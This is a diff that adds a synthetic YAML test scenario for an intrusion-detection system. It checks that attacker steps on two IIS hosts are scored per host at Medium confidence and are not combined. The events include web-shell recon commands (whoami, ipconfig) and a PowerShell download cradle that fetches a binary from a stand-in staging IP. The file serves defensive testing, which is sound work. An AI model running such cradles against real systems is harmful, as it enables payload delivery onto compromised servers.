@@ -1,0 +1,36 @@
+# Synthetic scenario (design decision 2026-12-13 A: a window never merges hosts). One attacker, two servers, ten
+# minutes: web52a runs whoami + ipconfig under its worker (VERIFY, RECON), web52b writes a page and runs a download
+# cradle (WRITE, DOWNLOAD). Four distinct steps across the two hosts, two per host: Medium on each, never AIA-SEQ.
+id: atk52_two_hosts_never_combine
+kind: attack
+title: 'Two hosts, two steps each, same attacker within 10 min - per-host windows never combine (Medium, no AIA-SEQ)'
+provenance:
+  - 'synthetic (design decision 2026-12-13: per-host keying; S13 behavioural check)'
+seed: 5252
+domain: corp.example.org
+assets:
+  - {host: web52a, ip: 192.0.2.152, site: a52.example.org, class: C, role: iis, os: WindowsServer2019}
+  - {host: web52b, ip: 192.0.2.153, site: b52.example.org, class: C, role: iis, os: WindowsServer2019}
+actors:
+  stage: 203.0.113.152
+events:
+  - {t: 0, host: web52a, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c whoami', step: VERIFY}
+  - {dt: 0.05, host: web52a, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: whoami}
+  - {t: 60, host: web52a, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c ipconfig /all', step: RECON}
+  - {t: 120, host: web52b, type: file_create, image: w3wp.exe, path: 'C:\inetpub\wwwroot\s52.aspx', size: 1500, step: WRITE}
+  - {t: 180, host: web52b, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -c "iwr http://203.0.113.152/t.bin -OutFile C:\ProgramData\t.bin"', step: DOWNLOAD}
+  - {dt: 0.3, host: web52b, type: network_conn, image: powershell.exe, dst: stage, dst_port: 80, remote_host: '203.0.113.152', bytes_in: 4096}
+expected:
+  aia:
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+    - {id: AIA-04, confidence: Medium, via: [edr]}
+  not_expected: [AIA-SEQ]
+  forbid_actions: [isolate, quarantine]
+  top_confidence: Medium
+  target_class: C
+  response:
+    A: 'auto-block IP, page; T0 prevention only'
+    B: 'auto-block IP, notify; T0 prevention only'
+    C: 'auto-block IP, notify; T0 prevention only'
+    D: 'block IP, notify; T0 prevention only'
+    E: 'notify; T0 prevention only'
